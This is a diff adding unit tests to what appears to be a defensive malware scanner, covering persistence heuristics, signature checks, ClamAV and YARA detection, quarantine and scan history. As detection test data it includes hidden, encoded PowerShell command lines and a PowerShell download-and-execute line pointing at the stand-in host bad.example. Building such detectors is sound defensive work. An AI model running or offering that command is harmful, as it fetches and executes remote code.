@@ -212,6 +212,217 @@ class TestSeverityAndConfig(unittest.TestCase):
         self.assertNotIn("secret", mask_key("abcd1234secretkey"))
 
 
+class TestHeuristicsPure(unittest.TestCase):
+    def test_extract_target(self):
+        from azul.heuristics import extract_target
+        self.assertEqual(extract_target(r'"C:\Program Files\App\app.exe" --flag')[0],
+                         r"C:\Program Files\App\app.exe")
+        self.assertEqual(extract_target(r"C:\Users\x\AppData\Local\evil.exe -hidden")[0],
+                         r"C:\Users\x\AppData\Local\evil.exe")
+        self.assertEqual(extract_target("powershell.exe -enc AAA==")[0], "powershell.exe")
+        self.assertEqual(extract_target("")[0], "")
+
+    def test_user_writable_detection(self):
+        from azul.heuristics import is_user_writable_path
+        self.assertTrue(is_user_writable_path(r"C:\Users\bob\AppData\Roaming\evil.exe", r"C:\Users\bob"))
+        self.assertTrue(is_user_writable_path(r"C:\Users\bob\Downloads\tool.exe", r"C:\Users\bob"))
+        self.assertFalse(is_user_writable_path(r"C:\Windows\System32\svchost.exe", r"C:\Users\bob"))
+        self.assertFalse(is_user_writable_path(r"C:\Program Files\App\app.exe", r"C:\Users\bob"))
+        self.assertTrue(is_user_writable_path("/home/bob/Downloads/x", "/home/bob"))
+
+    def test_unsigned_assessment(self):
+        from azul.heuristics import unsigned_assessment
+        self.assertIsNone(unsigned_assessment(r"C:\Users\bob\Downloads\a.exe", "Valid"))
+        self.assertIsNone(unsigned_assessment(r"C:\Users\bob\Downloads\a.exe", None))
+        sev, _score, _n = unsigned_assessment(r"C:\Users\bob\Downloads\a.exe", "NotSigned")
+        self.assertEqual(sev, "low")
+        sev2, _s2, notes2 = unsigned_assessment(r"C:\Users\bob\AppData\svchost.exe", "NotSigned")
+        self.assertEqual(sev2, "medium")  # masquerade name escalates
+        self.assertTrue(any("masquerad" in n for n in notes2))
+        sev3, _s3, _n3 = unsigned_assessment(r"C:\Users\bob\Downloads\a.exe", "HashMismatch")
+        self.assertEqual(sev3, "medium")
+
+    def test_script_abuse_reasons(self):
+        from azul.heuristics import script_abuse_reasons
+        reasons = script_abuse_reasons("powershell.exe", "powershell -WindowStyle Hidden -EncodedCommand AAA")
+        self.assertTrue(reasons)
+        self.assertEqual(script_abuse_reasons("notepad.exe", "notepad x.txt"), [])
+
+
+class TestPersistenceScan(unittest.TestCase):
+    def setUp(self):
+        try:
+            self.tmp = tempfile.TemporaryDirectory(ignore_cleanup_errors=True)
+        except TypeError:
+            self.tmp = tempfile.TemporaryDirectory()
+        self.base = Path(self.tmp.name)
+        self.store = IOCStore(self.base / "t.db")
+        self.scanner = Scanner(self.store)
+        self.scanner.heuristics = True
+
+    def tearDown(self):
+        self.store.close()
+        self.tmp.cleanup()
+
+    def test_ioc_target_is_high(self):
+        from azul.persistence import PersistenceEntry
+        target = self.base / "evil.exe"
+        target.write_bytes(b"MZ-persistence-payload")
+        h = hash_file(target)
+        self.store.upsert_iocs([IOCRecord(source="test", value=h["sha256"], ioc_type="sha256",
+                                          malware="win.persist", confidence=95)])
+        entry = PersistenceEntry("registry_run", "EvilRun", f'"{target}"', "HKCU Run")
+        threats, scanned = self.scanner.scan_persistence(entries=[entry])
+        self.assertEqual(scanned, 1)
+        self.assertEqual(len(threats), 1)
+        self.assertEqual(threats[0].kind, "persistence_hash")
+        self.assertEqual(threats[0].severity, "high")
+
+    def test_abused_interpreter_in_user_path_is_medium_heuristic(self):
+        from azul.persistence import PersistenceEntry
+        (self.base / "AppData").mkdir()
+        fake_ps = self.base / "AppData" / "powershell.exe"
+        fake_ps.write_bytes(b"not really powershell")
+        entry = PersistenceEntry("scheduled_task", "Upd",
+                                 f'powershell.exe -WindowStyle Hidden -EncodedCommand AAA '
+                                 f'# target under {self.base / "AppData"}',
+                                 "Task Scheduler")
+        # extract_target gives powershell.exe (bare name) — user-writable via AppData in command/location:
+        # simulate by pointing command at the fake binary path instead
+        entry = PersistenceEntry("scheduled_task", "Upd",
+                                 f'"{fake_ps}" -WindowStyle Hidden -EncodedCommand AAA',
+                                 "Task Scheduler")
+        threats, _ = self.scanner.scan_persistence(entries=[entry])
+        self.assertEqual(len(threats), 1)
+        self.assertEqual(threats[0].kind, "persistence")
+        self.assertIn("heuristic", threats[0].title.lower())
+
+    def test_benign_system_entry_not_flagged(self):
+        from azul.persistence import PersistenceEntry
+        entry = PersistenceEntry("service", "DiagTrack",
+                                 r'"C:\Windows\System32\svchost.exe" -k netsvcs', "Service")
+        threats, _ = self.scanner.scan_persistence(entries=[entry])
+        self.assertEqual(threats, [])
+
+    def test_unsigned_persistence_entry(self):
+        from unittest.mock import patch
+        from azul.persistence import PersistenceEntry
+        home_fake = self.base / "Downloads"
+        home_fake.mkdir()
+        target = home_fake / "updater.exe"
+        target.write_bytes(b"MZ-unsigned-updater")
+        entry = PersistenceEntry("registry_run", "Updater", f'"{target}"', "HKCU Run")
+        with patch("azul.scanner.authenticode_statuses",
+                   return_value={str(target): "NotSigned"}):
+            with patch.object(Path, "home", return_value=self.base):
+                threats, _ = self.scanner.scan_persistence(entries=[entry])
+        self.assertEqual(len(threats), 1)
+        self.assertIn("Unsigned persistence", threats[0].title)
+
+
+class TestEngines(unittest.TestCase):
+    def test_clamav_parse(self):
+        from azul.engines import parse_clamscan_output
+        out = ("C:\\Users\\bob\\Downloads\\a.exe: Win.Trojan.Agent-12345 FOUND\n"
+               "C:\\Users\\bob\\Downloads\\b.txt: OK\n----------- SCAN SUMMARY -----------")
+        hits = parse_clamscan_output(out)
+        self.assertEqual(hits, [(r"C:\Users\bob\Downloads\a.exe", "Win.Trojan.Agent-12345")])
+
+    def test_yara_shipped_rules_match_sample(self):
+        try:
+            import yara  # noqa: F401
+        except Exception:
+            self.skipTest("yara-python not installed")
+        from azul import engines
+        rules_dir = Path(__file__).resolve().parents[1] / "azul" / "rules"
+        try:
+            ctx = tempfile.TemporaryDirectory(ignore_cleanup_errors=True)
+        except TypeError:
+            ctx = tempfile.TemporaryDirectory()
+        with ctx as d:
+            store = IOCStore(Path(d) / "t.db")
+            scanner = Scanner(store)
+            scanner.yara_dirs = [str(rules_dir)]
+            sample = Path(d) / "dl.txt"  # .txt: host AV locks malicious-looking .ps1 files in temp
+            sample.write_text(
+                "powershell -WindowStyle Hidden Invoke-Expression "
+                "(New-Object Net.WebClient).DownloadString('http://bad.example/x.ps1')\n")
+            threats = scanner.yara_threats_for(sample)
+            store.close()
+        self.assertTrue(any(t.kind == "yara_match" for t in threats), threats)
+        self.assertTrue(any("AZUL_PowerShell_Download_Exec" in t.malware for t in threats))
+
+
+class TestHistoryStore(unittest.TestCase):
+    def test_record_and_alert_dedup(self):
+        from azul.models import ScanResult, Threat, utcnow_iso
+        try:
+            ctx = tempfile.TemporaryDirectory(ignore_cleanup_errors=True)
+        except TypeError:
+            ctx = tempfile.TemporaryDirectory()
+        with ctx as d:
+            store = IOCStore(Path(d) / "h.db")
+            res = ScanResult(started_at="2026-01-01T00:00:00Z", finished_at="2026-01-01T00:01:00Z",
+                             files_scanned=3, roots=["/tmp/x"],
+                             threats=[Threat(kind="file_hash", severity="high", score=90,
+                                             title="t", indicator="/tmp/x/evil.exe",
+                                             malware="Fam", path="/tmp/x/evil.exe")])
+            sid = store.record_scan(res, source="test")
+            self.assertGreaterEqual(sid, 1)
+            self.assertEqual(store.list_scans(5)[0]["threats_total"], 1)
+            stats = store.detection_stats()
+            self.assertEqual(stats["total_detections"], 1)
+            self.assertEqual(stats["top_malware_detected"][0]["name"], "Fam")
+            alert = Threat(kind="file_hash", severity="high", score=90, title="t",
+                           indicator="/tmp/x/other.exe", malware="Fam", path="/tmp/x/other.exe",
+                           detected_at=utcnow_iso())
+            self.assertTrue(store.record_alert(alert))
+            self.assertFalse(store.record_alert(alert))  # dedup window
+            store.close()
+
+
+class TestParallelAndResponses(unittest.TestCase):
+    def test_parallel_scan_matches_sequential(self):
+        with tempfile.TemporaryDirectory() as d:
+            base = Path(d)
+            scan = base / "s"; scan.mkdir()
+            evil = scan / "e.bin"; evil.write_bytes(b"evil-parallel")
+            (scan / "g.txt").write_text("good")
+            store = IOCStore(base / "p.db")
+            h = hashlib.sha256(b"evil-parallel").hexdigest()
+            store.upsert_iocs([IOCRecord(source="t", value=h, ioc_type="sha256",
+                                         malware="ParFam", confidence=90)])
+            res = Scanner(store).scan_paths([scan], scan_processes_flag=False,
+                                            scan_network_flag=False, use_cache=False, workers=2)
+            self.assertEqual(len(res.threats), 1)
+            self.assertEqual(res.files_scanned, 2)
+            store.close()
+
+    def test_terminate_spawned_process(self):
+        import subprocess as _sp
+        from azul.scanner import terminate_process
+        proc = _sp.Popen([sys.executable, "-c", "import time; time.sleep(60)"])
+        try:
+            ok, msg = terminate_process(proc.pid)
+            self.assertTrue(ok, msg)
+            proc.wait(timeout=10)
+            self.assertIsNotNone(proc.poll())
+        finally:
+            if proc.poll() is None:
+                proc.kill()
+
+    def test_quarantine_listing(self):
+        from azul.scanner import list_quarantine_entries
+        with tempfile.TemporaryDirectory() as d:
+            base = Path(d)
+            f = base / "bad.bin"; f.write_bytes(b"x")
+            meta = quarantine_file(f, base / "q")
+            entries = list_quarantine_entries(base / "q")
+            self.assertEqual(len(entries), 1)
+            self.assertEqual(entries[0]["original_path"], meta["original_path"])
+            self.assertTrue(entries[0]["exists"])
+
+
 class TestGuiTheme(unittest.TestCase):
     def test_dark_by_default_and_toggle(self):
         try:
@@ -240,6 +451,14 @@ class TestGuiTheme(unittest.TestCase):
                 app.dark_var.set(True)
                 app._apply_theme()
                 self.assertEqual(app.detail.cget("bg").lower(), DARK_PALETTE["field"])
+                # response/history widgets exist and history refresh is safe on an empty DB
+                self.assertTrue(hasattr(app, "notebook"))
+                self.assertTrue(hasattr(app, "scan_tree"))
+                self.assertTrue(hasattr(app, "det_tree"))
+                self.assertTrue(hasattr(app, "kill_btn"))
+                self.assertTrue(hasattr(app, "qmgr_btn"))
+                self.assertTrue(hasattr(app, "opt_persist"))
+                app._refresh_history()
             finally:
                 app._on_close()
 
